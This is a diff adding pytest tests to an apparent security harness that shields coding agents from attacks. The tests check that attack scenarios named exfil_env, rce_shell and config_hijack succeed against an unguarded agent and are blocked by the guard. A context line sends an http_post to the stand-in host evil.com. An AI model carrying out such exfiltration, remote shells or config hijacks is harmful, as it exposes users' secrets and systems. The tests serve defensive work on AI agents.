@@ -302,6 +302,37 @@ def test_firewall_uses_backend_allowlist():
     assert g.check("http_post", {"url": "http://evil.com/x", "body": "ok"}, repo, "t")[0] == "block"
 
 
+def test_real_coding_real_effects_and_cleanup():
+    import os
+    import real_coding as R
+    import coding_agent as CA
+    from firewall import CodingGuard
+    dirs = []
+    for sid, key in [("exfil_env", "exfiltrated"), ("rce_shell", "rce"),
+                     ("config_hijack", "config_hijacked")]:
+        scn = next(s for s in R.SCENARIOS if s["id"] == sid)
+        # undefended: the REAL effect happens
+        repo = R.build_repo(scn); dirs.append(repo.dir)
+        CA.run(scn["task"], repo, guard=None, live=False, toolset=R)
+        assert R.oracle(repo)[key] is True, sid
+        repo.cleanup()
+        assert not os.path.isdir(repo.dir)            # temp repo really deleted
+        # guarded: AEGIS blocks the real effect
+        repo = R.build_repo(scn)
+        CA.run(scn["task"], repo, guard=CodingGuard(live=False), live=False, toolset=R)
+        assert R.oracle(repo)[key] is False, sid
+        repo.cleanup()
+
+
+def test_real_coding_target_hardens():
+    from aegis.core.config import CampaignConfig
+    from aegis.engine.targets import RealCodingAgentTarget
+    t = RealCodingAgentTarget(CampaignConfig(target="coding_agent_real", live=False))
+    assert set(t.recon()["feasible"]) == {"exfil_env", "rce_shell", "config_hijack"}
+    full = t.attack(["fs", "exec", "egress", "rule_of_two", "judge"])
+    assert all(not f.landed for f in full)            # fully hardened
+
+
 def test_benchmark_runs_all_targets_full_protects():
     from aegis.eval import benchmark
     res = benchmark.run(live=False, trials=1)
